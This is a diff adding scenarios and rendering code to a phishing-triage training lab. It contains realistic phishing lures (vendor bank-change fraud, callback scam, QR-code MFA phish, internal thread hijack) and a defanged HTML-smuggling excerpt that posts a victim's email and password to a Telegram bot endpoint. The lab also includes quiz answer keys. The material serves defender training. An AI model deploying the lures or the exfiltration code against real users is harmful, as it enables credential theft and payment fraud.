+<p>Join our threat research team on <b>Dec 3 at 1 PM ET</b> for a 45-minute session on high-value SIEM detections for modern networks.</p>
+<ul><li>OT-to-IT lateral movement patterns</li><li>Abusing identity providers for persistence</li><li>Live Q&amp;A</li></ul>
+<p><a class="lk btn" data-href="https://info.lumenshield.io/webinar-siem-2027?utm_source=email&utm_campaign=dec-webinar">Save My Seat</a></p>
+<p style="font-size:11px;color:#777">You are receiving this because you downloaded content from Lumenshield. Lumenshield Inc., 400 Harbor Way, Anytown.
+<a class="lk" data-href="https://info.lumenshield.io/unsubscribe?e=hashed">Unsubscribe</a> · <a class="lk" data-href="https://info.lumenshield.io/preferences">Manage preferences</a></p>`, attachments:[] },
+ headers:`Return-Path: <bounce-412-88231@info.lumenshield.io>
+Received: from mta-12.mkto-sj.example (192.28.144.12)
+        by mx1.mail-gateway.example; Thu, 19 Nov 2026 16:00:09 +0000
+Authentication-Results: spf=pass smtp.mailfrom=info.lumenshield.io;
+        dkim=pass header.d=lumenshield.io;
+        dmarc=pass (p=QUARANTINE) header.from=info.lumenshield.io
+List-Unsubscribe: <https://info.lumenshield.io/unsubscribe?e=hashed>
+List-Unsubscribe-Post: List-Unsubscribe=One-Click
+Precedence: bulk
+From: Lumenshield Events <events@info.lumenshield.io>`,
+ tools:[
+  {n:"WHOIS – lumenshield.io", o:"Created: 2017-05-22\nRegistrant: Lumenshield Inc."},
+  {n:"URL reputation", o:"Category: Information Security / Marketing\nWeb proxy: ALLOWED\nNo malicious detections."},
+  {n:"Email gateway classification", o:"Bulk: score 92 (marketing). Not malicious."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:2, why:"Legitimate marketing from a real vendor via a marketing automation platform – unwanted perhaps, but not malicious."},
+  {q:"Which headers indicate bulk marketing mail rather than a targeted attack?", opts:["Precedence: bulk and List-Unsubscribe / One-Click headers sent via a marketing MTA","The Return-Path","The Subject line","The date"], a:0, why:"Marketing platforms add List-Unsubscribe and Precedence: bulk; DKIM aligns with the vendor's established domain."},
+  {q:"How is confirmed spam typically handled?", opts:["High-priority incident with forced password resets","Advise the user to delete it and how to block the sender locally (or unsubscribe if trusted); no incident required","Wipe the user's device","Block the vendor's entire IP range"], a:1, why:"Spam/marketing is low-risk – user education and local blocking."},
+  {q:"Is clicking 'Unsubscribe' safe here?", opts:["Never click unsubscribe in any email","For a verified, reputable sender it's reasonable; for unknown/suspicious senders, use the Outlook Block Sender option instead","Only on a personal device","Only after forwarding to IT"], a:1, why:"On real spam from unknown senders, unsubscribe links can confirm your address is live or be malicious. Context matters."}
+ ],
+ flags:["(Not malicious) – Established vendor domain (2017)","Aligned DKIM/DMARC","Standard bulk/List-Unsubscribe headers","User had prior relationship (whitepaper download)","No credential or payment request"]
+},
+/* ---------------- LEVEL 3 – ADVANCED ---------------- */
+{
+ id:8, level:3, title:"Vendor Banking Details Update", verdict:"Phishing",
+ role:"You are an Accounts Payable analyst. Atlas Fieldworks Supply (from Scenario 5) is a trusted vendor you pay monthly.",
+ email:{ fromName:"Jorge Moreno", fromAddr:"j.moreno@atlasfieldworks.com", to:"ap-invoices@"+ORG.domain, date:"Thu 11/19/2026 3:47 PM",
+  subject:"[EXTERNAL] RE: Invoice INV-2026-11873 – PO 4500918821 – Updated Remittance", banners:["ext"], color:"#2e7d32",
+  body:`<p>Hello AP team,</p>
+<p>Following our annual audit, we have moved our receivables to a new banking partner. Please update our remittance details <b>before</b> processing INV-2026-11873 so that payment is not returned.</p>
+<p>Bank: Coastal Commerce Bank<br>Routing: 0XX-XXX-118 &nbsp; Account: ****9032</p>
+<p>The signed bank letter is attached for your records. As our old account is being closed this week, kindly confirm once updated. Please reply directly to this email as I'm traveling and not reachable by phone.</p>
+<p>Best regards,<br>Jorge Moreno<br>Finance Director · Atlas Fieldworks Supply</p>
+<div class="quote"><b>From:</b> Atlas Fieldworks – Accounts Receivable &lt;ar@atlasfieldworks.com&gt;<br><b>Sent:</b> Wed 11/18/2026 10:02 AM<br><b>Subject:</b> Invoice INV-2026-11873 – PO 4500918821<br>Good morning, please find attached invoice INV-2026-11873 ...</div>`,
+  attachments:[{name:"Bank_Change_Letter_Signed.pdf", size:"88 KB", detail:"Type: PDF (no scripts, no links)\nSandbox: CLEAN – no malicious behavior\nContent: Letterhead with copied logo, new bank details, signature image. Metadata author: 'admin', created 11/19/2026 3:31 PM with an online PDF editor."}] },
+ headers:`Return-Path: <j.moreno@atlasfieldworks.com>
+Received: from mail-bn8nam12on2101.outbound.protection.outlook.com (40.107.237.101)
+        by mx1.mail-gateway.example; Thu, 19 Nov 2026 20:47:51 +0000
+Authentication-Results: spf=pass smtp.mailfrom=atlasfieldworks.com;
+        dkim=pass header.d=atlasfieldworks.com;
+        dmarc=pass (p=QUARANTINE) header.from=atlasfieldworks.com
+From: Jorge Moreno <j.moreno@atlasfieldworks.com>
+Reply-To: Jorge Moreno <j.moreno@atlasfieldworks-co.com>
+Subject: RE: Invoice INV-2026-11873 - PO 4500918821 - Updated Remittance
+X-Originating-IP: [102.89.33.71]`,
+ tools:[
+  {n:"WHOIS – atlasfieldworks-co.com", o:"Created: 2026-11-18 (yesterday)\nRegistrar: privacy protected"},
+  {n:"GeoIP – 102.89.33.71", o:"Country: Nigeria · ASN: mobile carrier\n(Vendor is based in Ohio, USA)"},
+  {n:"Vendor master (ERP)", o:"Bank on file: ****4471\nVerified AR phone: +1 (614) 555-0142 (training number)\nNo pending bank change requests."},
+  {n:"Phone verification (simulated)", o:"Called Atlas AR on the number from the vendor master: 'We have NOT changed banks. Jorge's mailbox was flagged by our IT for suspicious sign-ins this morning.'"}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"Vendor Email Compromise (VEC): the real vendor mailbox was compromised and is being used to redirect payments."},
+  {q:"SPF/DKIM/DMARC all pass on the real vendor domain. Which header gives the attack away?", opts:["Return-Path","Reply-To points to a different, newly registered lookalike domain (atlasfieldworks-co.com)","Authentication-Results","Received"], a:1, why:"Attackers set Reply-To to a domain they control so your replies leave the compromised mailbox and go to them – even if the vendor resets the password."},
+  {q:"Which response playbook should drive follow-up once confirmed?", opts:["Malware playbook","Compromised Third Party playbook (contact the vendor, block the lookalike, keep the sender monitored until written remediation confirmation)","Account playbook for your own user","No playbook – just delete"], a:1, why:"The source is a trusted partner's compromised account. Inform them, block as needed, and unblock only after written confirmation of remediation."},
+  {q:"How must the AP analyst verify the bank change?", opts:["Reply to the email asking for confirmation","Call the number in the email signature","Call the vendor using the contact number already held in the vendor master, and follow the bank-change control process","Accept it because the PDF is signed"], a:2, why:"Out-of-band verification must use independently sourced contact details. Never rely on data inside the suspicious message."}
+ ],
+ flags:["Payment detail change request","Reply-To on a lookalike domain registered yesterday","Thread hijack of a genuine invoice conversation","Urgency ('old account closing this week')","Discourages phone verification ('traveling')","Originating IP inconsistent with vendor location","Clean PDF – no malware needed for BEC"]
+},
+{
+ id:9, level:3, title:"GitLab: New Personal Access Token", verdict:"Legitimate",
+ role:"You are a SOAR engineer. Five minutes ago you created a personal access token named 'ci-runner-deploy' in your gitlab.com account.",
+ email:{ fromName:"GitLab", fromAddr:"gitlab@mg.gitlab.com", to:"you@"+ORG.domain, date:"Fri 11/20/2026 1:22 PM",
+  subject:"[EXTERNAL] A new personal access token has been created", banners:["ext"], color:"#e24329",
+  body:`<p>Hi Alex,</p>
+<p>A new personal access token, named <b>ci-runner-deploy</b>, has been created.</p>
+<p>You can check it in <a class="lk" data-href="https://gitlab.com/-/user_settings/personal_access_tokens">Access Tokens</a> in your user settings.</p>
+<p style="font-size:12px;color:#777">You're receiving this email because of your account on gitlab.com.
+<a class="lk" data-href="https://gitlab.com/-/profile/notifications">Manage all notifications</a> · <a class="lk" data-href="https://about.gitlab.com/support/">Help</a></p>`, attachments:[] },
+ headers:`Return-Path: <bounce+5ad2.83e@mg.gitlab.com>
+Received: from m42-8.mailgun.net (m42-8.mailgun.net [69.72.42.8])
+        by mx1.mail-gateway.example; Fri, 20 Nov 2026 18:22:10 +0000
+Authentication-Results: spf=pass smtp.mailfrom=mg.gitlab.com;
+        dkim=pass header.d=gitlab.com;
+        dmarc=pass (p=REJECT) header.from=mg.gitlab.com
+From: GitLab <gitlab@mg.gitlab.com>
+Subject: A new personal access token has been created`,
+ tools:[
+  {n:"WHOIS – gitlab.com", o:"Created: 2011 · Registrant: GitLab Inc."},
+  {n:"URL check – link destinations", o:"All links resolve to gitlab.com / about.gitlab.com – no redirects, no tracking wrappers to third-party domains."},
+  {n:"Your GitLab audit log", o:"11/20/2026 13:22 – Personal access token 'ci-runner-deploy' created from your corporate IP."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:1, why:"An expected security notification for an action you just performed, from the vendor's real domain, linking only to the real site."},
+  {q:"The message was relayed by mailgun.net. Is that suspicious?", opts:["Yes – it should come from gitlab.com servers","No – many SaaS vendors use email service providers; what matters is that DKIM (d=gitlab.com) and DMARC align with the From domain","Yes – Mailgun is only used by attackers","Can't tell"], a:1, why:"ESP relays (Mailgun, SendGrid, SES) are normal. Check alignment, not the relay name."},
+  {q:"What would change your verdict to suspicious?", opts:["If it said 'Hi Alex'","If you had NOT created a token – then it's either a phishing lure or a real alert that someone else accessed your account; either way, go to gitlab.com directly and check","If it had an EXTERNAL banner","If it was sent in the afternoon"], a:1, why:"Unexpected security notices are a top lure – and sometimes real compromise indicators. Never click through; verify by navigating directly."},
+  {q:"Key lesson from this scenario?", opts:["Every external email with a link is phishing","Context (did I just do this?) + alignment + true link destinations lets you clear legitimate mail quickly and avoid alert fatigue","Always report everything","SPF pass alone proves legitimacy"], a:1, why:"Good triage is about accurate verdicts – over-reporting legitimate mail wastes analyst time too."}
+ ],
+ flags:["(None) – Action matches what you just did","DKIM aligned to gitlab.com; DMARC p=REJECT pass","Links go only to gitlab.com","No credential prompt or urgency","Audit log confirms the event"]
+},
+{
+ id:10, level:3, title:"Order Confirmation – Renewal Charged", verdict:"Phishing",
+ role:"You are a maintenance engineer. You do not own any 'Total Tech Protection' plan.",
+ email:{ fromName:"Billing Department", fromAddr:"billing.dept0371@gmail.com", to:"you@"+ORG.domain, date:"Wed 11/18/2026 8:03 AM",
+  subject:"[EXTERNAL] Order Confirmation #TTP-48821930 – Auto-Renewal Successful", banners:["ext","first"], color:"#1565c0",
+  body:`<p>Dear Customer,</p>
+<p>Thank you for renewing your <b>Total Tech Protection – Premium (3 Devices)</b> subscription. Your account has been charged <b>$499.99</b>.</p>
+<p>Invoice details are attached. This amount will reflect on your statement within 24–48 hours.</p>
+<p>If you did not authorize this renewal or wish to cancel and receive a full refund, please call our Billing Support within 24 hours:</p>
+<p style="font-size:18px;font-weight:700">📞 +1 (8XX) 555-0199</p>
+<p>Thank you,<br>Billing Department</p>`,
+  attachments:[{name:"Invoice_TTP48821930.pdf", size:"61 KB", detail:"Type: PDF (image only – no text layer)\nNo links, no scripts. Sandbox: CLEAN\nContent: Image of an invoice with the same phone number. No company address."}] },
+ headers:`Return-Path: <billing.dept0371@gmail.com>
+Received: from mail-sor-f69.google.com (209.85.220.69)
+Authentication-Results: spf=pass smtp.mailfrom=gmail.com; dkim=pass header.d=gmail.com; dmarc=pass header.from=gmail.com
+From: Billing Department <billing.dept0371@gmail.com>
+Bcc: (147 recipients – hidden)
+Subject: Order Confirmation #TTP-48821930 – Auto-Renewal Successful`,
+ tools:[
+  {n:"Email gateway", o:"Attachment: clean. URLs: none. Classified 'Unlikely a Threat' by automated scanning."},
+  {n:"OSINT – phone number", o:"Number reported on scam-tracking sites as callback ('refund') scam line; callers are directed to install remote-access software."},
+  {n:"Message trace", o:"Same message to 147 corporate users via BCC."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"Callback phishing / Telephone-Oriented Attack Delivery (TOAD). The phone call is the payload."},
+  {q:"Why did automated scanning call this 'Unlikely a Threat'?", opts:["Because it is safe","There are no URLs and the attachment is a clean image-only PDF – nothing for scanners to detonate. The malicious step happens over the phone","Gmail is whitelisted","The gateway was down"], a:1, why:"TOAD deliberately avoids links and malware. This is why human review of 'Unlikely a Threat' reports matters."},
+  {q:"What typically happens if the victim calls the number?", opts:["They get a refund","The 'agent' persuades them to install remote-access software or log into banking 'to process the refund', enabling fraud or a network foothold","Nothing","The call is recorded for training"], a:1, why:"Callback scams commonly lead to remote access tools (AnyDesk, etc.) being installed on corporate devices."},
+  {q:"Which category best fits?", opts:["Credential Harvester","Social Engineering (no link/attachment payload; elicits a response via phone)","Malicious Download","Whale Phishing"], a:1, why:"It aims to elicit a response by phone. Escalate if any user called and installed software (move to Malware/Account playbooks)."}
+ ],
+ flags:["Unexpected charge for a product you don't own","Free-mail 'billing department'","Phone number as the call to action","Generic 'Dear Customer'","Urgency (24 hours) + refund lure","BCC to 147 users","No links – designed to evade scanners"]
+},
+/* ---------------- LEVEL 4 – EXPERT ---------------- */
+{
+ id:11, level:4, title:"MFA Re-Enrollment (QR Code)", verdict:"Phishing",
+ role:"You are an operations shift lead. Your phone is a personal device not enrolled in corporate MDM.",
+ email:{ fromName:"Microsoft 365 Security", fromAddr:"noreply@hvac-partners-ohio.com", to:"you@"+ORG.domain, date:"Tue 11/17/2026 5:58 AM",
+  subject:"[EXTERNAL] Action Required: Re-register Microsoft Authenticator – you@"+ORG.domain, banners:["ext","first"], color:"#0078d4",
+  body:`<p style="font-weight:600;font-size:16px">Microsoft Authenticator – Security Update</p>
+<p>Your multi-factor authentication registration expires today. Scan the QR code in the attached document with your mobile phone to keep access to Outlook and Teams.</p>
+<p style="font-size:12px;color:#777">Reference: you@${ORG.domain} · Ticket MFA-20261117-8841</p>`,
+  attachments:[{name:"MFA_Reenroll_you.pdf", size:"38 KB", qr:true, detail:"Type: PDF, single page with an embedded QR image and Microsoft logo.\nNo clickable links (evades URL rewriting / sandbox).\nDecoded QR → hxxps://login.microsoftonline.com.auth-verify[.]cfd/?u=you@"+ORG.domain+"\nVictim email pre-filled in URL."}] },
+ headers:`Return-Path: <noreply@hvac-partners-ohio.com>
+Received: from mail.hvac-partners-ohio.com (cpanel-88.sharedhost.example [198.54.120.66])
+        by mx1.mail-gateway.example; Tue, 17 Nov 2026 10:58:30 +0000
+Authentication-Results: spf=pass smtp.mailfrom=hvac-partners-ohio.com;
+        dkim=pass header.d=hvac-partners-ohio.com;
+        dmarc=pass (p=NONE) header.from=hvac-partners-ohio.com
+From: "Microsoft 365 Security" <noreply@hvac-partners-ohio.com>
+Subject: Action Required: Re-register Microsoft Authenticator`,
+ tools:[
+  {n:"QR decode – attachment", o:"URL: hxxps://login.microsoftonline.com.auth-verify[.]cfd/?u=you@"+ORG.domain+"\nRegistered domain: auth-verify.cfd (created 2026-11-16)"},
+  {n:"urlscan.io (private)", o:"Adversary-in-the-Middle (AiTM) reverse proxy relaying the real Microsoft sign-in.\nCaptures password AND session cookie – bypasses push/OTP MFA."},
+  {n:"WHOIS – hvac-partners-ohio.com", o:"Created: 2015. Legitimate small business on shared hosting – likely compromised and used as a sending relay."},
+  {n:"Entra ID sign-in logs (user who scanned)", o:"06:04 Successful sign-in + MFA satisfied – IP 5.181.xx.xx (NL), user agent: python-requests\n06:06 New inbox rule created: move messages containing 'invoice' to RSS Feeds"}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"Quishing (QR-code phishing) leading to an AiTM credential and session-token harvester."},
+  {q:"Why do attackers put the link inside a QR code in a PDF?", opts:["QR codes look more professional","It evades URL scanning/rewriting and moves the victim to a personal phone outside corporate web filtering and EDR","QR codes are encrypted","Microsoft only uses QR codes"], a:1, why:"The URL never appears as text in the email, and the phone bypasses web proxy and EDR protections."},
+  {q:"The sender domain is a real 11-year-old HVAC business with passing DMARC. What does that suggest?", opts:["It's legitimate","The attacker is using a compromised third-party mailbox/hosting to borrow its reputation – brand (Microsoft) and sending domain don't match","Microsoft outsources MFA to HVAC companies","DMARC p=NONE means it's spoofed"], a:1, why:"A Microsoft security notice will never come from an unrelated small business. Brand ≠ sender = phish."},
+  {q:"Sign-in logs show a successful MFA'd login from NL and a new inbox rule. What priority and actions apply?", opts:["P5 – just delete the email","High priority (P2) account compromise: revoke all sessions/refresh tokens, force password reset, remove malicious inbox rule, re-register MFA, review mailbox activity, and follow the Account playbook","Only reset the password","Wait to see if more alerts fire"], a:1, why:"A threat actor has accessed the account. Password reset alone doesn't kill stolen session cookies – revoke sessions too. Inbox rules signal BEC staging."}
+ ],
+ flags:["Brand (Microsoft) doesn't match sender domain","QR code instead of a link","Minimal body text (evades content filters)","Victim email pre-filled in URL","Subdomain trick: login.microsoftonline.com.auth-verify.cfd","Very new .cfd domain","Early-morning send, MFA 'expiry' urgency"]
+},
+{
+ id:12, level:4, title:"Remittance Advice (HTML Attachment)", verdict:"Phishing",
+ role:"You are a treasury analyst. You regularly receive remittance advices from banks and customers.",
+ email:{ fromName:"ACH Remittance Services", fromAddr:"remittance@payments-advice.net", to:"you@"+ORG.domain, date:"Mon 11/16/2026 2:11 PM",
+  subject:"[EXTERNAL] Remittance Advice – Payment Sent 11/16 – Ref 88213", banners:["ext","first"], color:"#00695c",
+  body:`<p>Hello,</p>
+<p>A payment has been sent to your organization. Please see the attached remittance advice for details.</p>
+<p>Remittance Ref: 88213 · Amount: $74,215.60</p>
+<p>Regards,<br>ACH Remittance Services</p>`,
+  attachments:[{name:"Remittance_Advice_88213.htm", size:"12 KB", code:true, detail:"Type: HTML (opens in local browser, not sandboxed by email client)\nStatic analysis excerpt (defanged):"}] },
+ headers:`Return-Path: <remittance@payments-advice.net>
+Received: from smtp.payments-advice.net (unknown [194.26.29.113])
+Authentication-Results: spf=pass smtp.mailfrom=payments-advice.net; dkim=none; dmarc=none
+From: ACH Remittance Services <remittance@payments-advice.net>
+Content-Type: multipart/mixed; boundary="b1_9f2"
+Content-Disposition: attachment; filename="Remittance_Advice_88213.htm"`,
+ tools:[
+  {n:"Static analysis – .htm attachment", o:"• Large base64 blob decoded at runtime with atob() then document.write()\n• Victim email hard-coded: you@"+ORG.domain+"\n• Renders fake Microsoft 'session expired' sign-in locally (no URL to scan)\n• Exfil: fetch POST to hxxps://api.telegram[.]org/bot<REDACTED>/sendMessage\n• Anti-analysis: disables right-click and F12"},
+  {n:"Sandbox", o:"Verdict: MALICIOUS – HTML smuggling credential phish.\nNetwork: POST to Telegram Bot API after form submission."},
+  {n:"WHOIS – payments-advice.net", o:"Created: 2026-11-10 · privacy protected"}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"HTML-attachment credential phishing (HTML smuggling)."},
+  {q:"Why is an .htm/.html attachment high-risk compared with a PDF?", opts:["It isn't","It opens in the local browser and can run JavaScript to build a phishing page or drop a file entirely client-side – there may be no URL for the gateway to scan","HTML files are larger","Outlook blocks them anyway"], a:1, why:"HTML smuggling assembles the payload on the endpoint, bypassing URL and network-based defenses."},
+  {q:"What does the hard-coded victim email address indicate?", opts:["The sender knows you","The kit was generated per-recipient to pre-fill the login field and appear legitimate – it also confirms the campaign targeted you specifically","It's a bug","It's how remittance files work"], a:1, why:"Per-recipient personalization increases trust and success rate."},
+  {q:"The exfiltration goes to the Telegram Bot API. Why does that matter for defenders?", opts:["Telegram is always blocked","Attackers abuse a legitimate, widely-allowed service, so domain blocking is harder; detection should look for POSTs to api.telegram.org from browsers/endpoints that don't normally use it","It means the attacker is in Russia","It means no data was stolen"], a:1, why:"Living-off-trusted-services. Hunt in proxy logs for unusual api.telegram.org traffic from users who opened the attachment."}
+ ],
+ flags:["Unexpected .htm attachment","Large sum to create curiosity","Obfuscated JavaScript (atob + document.write)","Victim email pre-filled","Exfil via Telegram Bot API","New sending domain, no DKIM/DMARC","Vague sender ('ACH Remittance Services') with no bank named"]
+},
+{
+ id:13, level:4, title:"RE: Production Line Settings (Internal)", verdict:"Phishing",
+ role:"You are a controls engineer. You have been working with Priya Raman on line settings for Plant 7 all month.",
+ email:{ fromName:"Priya Raman", fromAddr:"priya.raman@"+ORG.domain, to:"you@"+ORG.domain+"; Controls Engineering DL", date:"Sat 11/21/2026 3:12 AM",
+  subject:"RE: Plant 7 line settings review – updated file", banners:[], color:"#5d4037",
+  body:`<p>Hi all,</p>
+<p>Kindly find the updated line settings for review before Monday. File was too large for email so I've shared via secure link:</p>
+<p><a class="lk" data-href="https://plant7-settings-review.pages.dev/sharepoint/doc?id=line_v7">📎 Plant7_Line_Settings_v7.xlsx (SharePoint)</a></p>
+<p>Kindly login with your company email to view.</p>
+<p>Thanks,<br>Priya</p>
+<div class="quote"><b>From:</b> You<br><b>Sent:</b> Thu 11/19/2026 4:40 PM<br><b>To:</b> Priya Raman<br><b>Subject:</b> RE: Plant 7 line settings review<br>Thanks Priya – can you send v7 once the sensor changes are in? I'll review Monday.</div>`, attachments:[] },
+ headers:`Return-Path: <priya.raman@${ORG.domain}>
+Received: from PH0PR11MB4321.namprd11.prod.outlook.com by SN6PR11MB5678.namprd11.prod.outlook.com with HTTPS; Sat, 21 Nov 2026 08:12:40 +0000
+Authentication-Results: spf=pass smtp.mailfrom=${ORG.domain}; dkim=pass header.d=${ORG.domain}; dmarc=pass header.from=${ORG.domain}
+X-MS-Exchange-Organization-AuthAs: Internal
+X-MS-Exchange-Organization-AuthSource: PH0PR11MB4321.namprd11.prod.outlook.com
+X-MS-Exchange-Organization-Network-Message-Id: 6c1e...
+From: Priya Raman <priya.raman@${ORG.domain}>
+To: you@${ORG.domain}; Controls Engineering DL (64 members)`,
+ tools:[
+  {n:"URL check – plant7-settings-review.pages.dev", o:"Hosted on Cloudflare Pages (legitimate free hosting, commonly abused).\nCreated 11/21/2026 03:05. Page is a SharePoint/Microsoft login clone.\nNOT the corporate SharePoint tenant ("+ORG.spo+")."},
+  {n:"Entra ID sign-in logs – Priya Raman", o:"11/20 22:41 Sign-in from 185.xx.xx.xx (RO) via AiTM proxy, MFA satisfied by stolen session token\n11/21 02:55 Mailbox searched for 'settings', 'plant', 'invoice'\n11/21 03:12 Sent 1 message to DL (64 recipients)"},
+  {n:"Defender – Suspicious email sending patterns", o:"Alert: Internal user sent a link to a newly observed domain to 64 recipients outside normal working hours."},
+  {n:"Priya (contacted on desk phone Monday)", o:"'I didn't send anything Saturday. I did sign in to a DocuSign link on Friday night...'"}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"Internal account compromise used for thread-hijack spear phishing. Every technical check on the sender passes because it IS her real mailbox."},
+  {q:"With no EXTERNAL banner and all auth passing, which indicators reveal the attack?", opts:["None – internal mail is always safe","Sent at 3 AM Saturday to a 64-person DL, 'SharePoint' link actually goes to pages.dev, uncharacteristic wording ('Kindly login'), and a login prompt to view an internal file","The subject starts with RE:","It has a quoted reply"], a:1, why:"When the sender is real, triage the behavior and the link destination, not the address."},
+  {q:"What category and priority best apply?", opts:["Spam / P5","Spear Phishing from a compromised internal account – Account Compromise at high priority (P2), escalating if OT credentials were exposed","Social Engineering / P4","Whale Phishing / P3"], a:1, why:"A threat actor has accessed an internal account and is phishing within the organization; controls engineers may hold access that matters to production systems."},
+  {q:"Which containment steps are correct? (Best answer)", opts:["Delete the email from your inbox only","Disable/revoke Priya's sessions and reset credentials (Account playbook), purge the message from all 64 mailboxes, block the pages.dev URL in the proxy, identify anyone who clicked/entered credentials and force their password resets, and review OT access","Only block the URL","Ask Priya to change her password next week"], a:1, why:"Contain the compromised account, purge the lure, block the infrastructure and scope secondary victims – especially given CNI exposure."}
+ ],
+ flags:["Genuine internal account – compromised","Thread hijack of a real conversation","Sent 3 AM on a Saturday to a large DL","Link text says SharePoint, destination is pages.dev","Login required to view an 'internal' file","Out-of-character phrasing ('Kindly')","Sign-in logs show AiTM + foreign IP"]
+}
+];
+
+/* ===================== STATE ===================== */
+let cur = 0;
+let st = JSON.parse(localStorage.getItem("phishing-triage-lab")||"{}"); // {id:{ans:{qi:choice}, notes:""}}
+const save = ()=>localStorage.setItem("phishing-triage-lab",JSON.stringify(st));
+const esc = s=>String(s).replace(/[&<>"]/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c]));
+const LV = {1:"Novice",2:"Intermediate",3:"Advanced",4:"Expert"};
+
+function renderList(){
+  let h="";
+  [1,2,3,4].forEach(l=>{
+    h+=`<h3>Level ${l} · ${LV[l]}</h3>`;
+    S.forEach((s,i)=>{ if(s.level!==l) return;
+      const a=(st[s.id]||{}).ans||{}; const n=Object.keys(a).length;
+      const done=n===s.questions.length;
+      h+=`<div class="sc ${i===cur?'act':''}" onclick="go(${i})"><span class="lv lv${l}">L${l}</span><span class="t">${s.id}. ${esc(s.title)}</span><span class="st ${done?'done':''}">${n}/${s.questions.length}</span></div>`;
+    });
+  });
+  document.getElementById("list").innerHTML=h;
+  // score
+  let c=0,t=0; S.forEach(s=>{const a=(st[s.id]||{}).ans||{}; s.questions.forEach((q,qi)=>{ if(a[qi]!==undefined){t++; if(a[qi]===q.a)c++;} });});
+  const total=S.reduce((x,s)=>x+s.questions.length,0);
+  document.getElementById("score").textContent=`Score: ${c} / ${t} answered · ${total} total`;
+}
+function go(i){cur=i; tab="msg"; setTabs(); render();}
+let tab="msg";
+function setTabs(){document.querySelectorAll(".tab").forEach(t=>t.classList.toggle("act",t.dataset.t===tab));}
+document.querySelectorAll(".tab").forEach(t=>t.onclick=()=>{tab=t.dataset.t;setTabs();renderPane();});
+
+function qrHTML(){
+  // decorative QR-style pattern (not a scannable code)
+  let cells=""; let seed=7;
+  const rnd=()=>{seed=(seed*9301+49297)%233280;return seed/233280;};
+  const finder=(r,c)=>{const f=[[0,0],[0,18],[18,0]];for(const[a,b]of f){if(r>=a&&r<a+7&&c>=b&&c<b+7){const rr=r-a,cc=c-b;return (rr===0||rr===6||cc===0||cc===6||(rr>=2&&rr<=4&&cc>=2&&cc<=4))?1:0;}}return -1;};
+  for(let r=0;r<25;r++)for(let c=0;c<25;c++){const f=finder(r,c);const on=f===-1?rnd()>.5:f===1;cells+=`<i style="background:${on?'#000':'#fff'}"></i>`;}
+  return `<div class="qr">${cells}</div>`;
+}
+const SMUGGLE = `&lt;script&gt;
+  /* defanged training excerpt */
+  var e = "you@${ORG.domain}";
+  var b = "PGh0bWw+PGhlYWQ+PHRpdGxlPlNpZ24gaW4...";   // ~9 KB base64
+  document.write(atob(b));                           // builds fake login page locally
+  document.oncontextmenu = function(){return false};
+  function s(p){ fetch("hxxps://api.telegram[.]org/bot&lt;REDACTED&gt;/sendMessage",
+        {method:"POST", body:"chat_id=&lt;REDACTED&gt;&amp;text="+e+":"+p}); }
+&lt;/script&gt;`;
+
+function renderPane(){
+  const s=S[cur], m=s.email, p=document.getElementById("pane");
+  if(tab==="msg"){
+    const ban=m.banners.map(b=>b==="ext"?`<div class="ban ext">${esc(EXT_BANNER)}</div>`:`<div class="ban first">${esc(FIRST_BANNER)}</div>`).join("");
+    const att=m.attachments.length?`<div class="att">${m.attachments.map((a,i)=>`<span onclick="showAtt(${i})">📎 ${esc(a.name)} (${a.size})</span>`).join("")}</div>`:"";
+    const ini=m.fromName.split(" ").map(x=>x[0]).join("").slice(0,2).toUpperCase();
+    p.innerHTML=`<div class="mail">
+      <div class="subj">${esc(m.subject)}</div>
+      <div class="meta"><div class="av" style="background:${m.color}">${esc(ini)}</div>
+        <div><div class="who"><b>${esc(m.fromName)}</b> <span class="addr">&lt;${esc(m.fromAddr)}&gt;</span></div>
+        <div class="rc">To: ${esc(m.to)}</div></div><div class="dt">${esc(m.date)}</div></div>
+      ${ban}${att}<div class="body">${m.body}</div>
+      <div class="statusbar" id="sb">Hover over links to inspect the real destination · Click attachments to inspect them safely</div></div>`;
+    p.querySelectorAll("a.lk").forEach(a=>{
+      a.onmouseenter=()=>document.getElementById("sb").textContent="🔗 "+a.dataset.href;
+      a.onmouseleave=()=>document.getElementById("sb").textContent="Hover over links to inspect the real destination · Click attachments to inspect them safely";
+      a.onclick=e=>{e.preventDefault();toast("🛑 Lab link disabled. Real destination:<br><code>"+esc(a.dataset.href)+"</code>");};
+    });
+  } else if(tab==="hdr"){
+    p.innerHTML=`<p class="small">Raw internet headers (abridged). Read the <b>Received</b> chain bottom-up; compare <b>From</b>, <b>Return-Path</b> and <b>Reply-To</b>; check <b>Authentication-Results</b> alignment.</p><pre class="hdr"></pre>`;
+    p.querySelector("pre").textContent=s.headers;
+  } else if(tab==="tools"){
+    p.innerHTML=`<p class="small">Simulated enrichment results. Expand each tool as you would in a real investigation (WHOIS, URL scan, sandbox, logs).</p>`+
+      s.tools.map(t=>`<div class="tool"><div class="th" onclick="this.parentNode.classList.toggle('open')">${esc(t.n)}<span>▾</span></div><div class="tb"><pre>${esc(t.o)}</pre></div></div>`).join("");
+  } else {
+    const n=(st[s.id]||{}).notes||"";
+    p.innerHTML=`<p class="small">Document your analysis as you would in a case: sender, envelope sender, Reply-To, auth results, URLs (defanged), attachments/hashes, social-engineering tactics, verdict, actions.</p>
+    <textarea id="nt" style="min-height:320px" placeholder="Envelope sender:\nHeader From:\nReply-To:\nSPF/DKIM/DMARC:\nURLs (defanged):\nAttachments:\nSocial engineering tactics:\nVerdict & category:\nActions:">${esc(n)}</textarea>`;
+    document.getElementById("nt").oninput=e=>{st[s.id]=st[s.id]||{ans:{}};st[s.id].notes=e.target.value;save();};
+  }
+}
+function showAtt(i){
+  const a=S[cur].email.attachments[i];
+  let x=`<h2>📎 ${esc(a.name)}</h2><p class="small">Opened in the lab's safe viewer – nothing executes.</p><pre class="hdr">${esc(a.detail)}</pre>`;
